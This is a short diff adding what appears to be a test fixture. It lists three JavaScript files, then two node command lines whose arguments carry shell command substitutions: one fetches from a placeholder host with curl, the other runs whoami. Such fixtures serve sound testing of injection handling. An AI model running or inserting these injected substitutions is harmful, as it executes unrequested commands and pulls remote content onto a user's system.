@@ -1,0 +1,6 @@
+js|a.js||holds 
+js|b.js||holds 
+js|c.js||
+---
+node a.js $(curl http://x.invalid/a)
+node b.js `whoami`
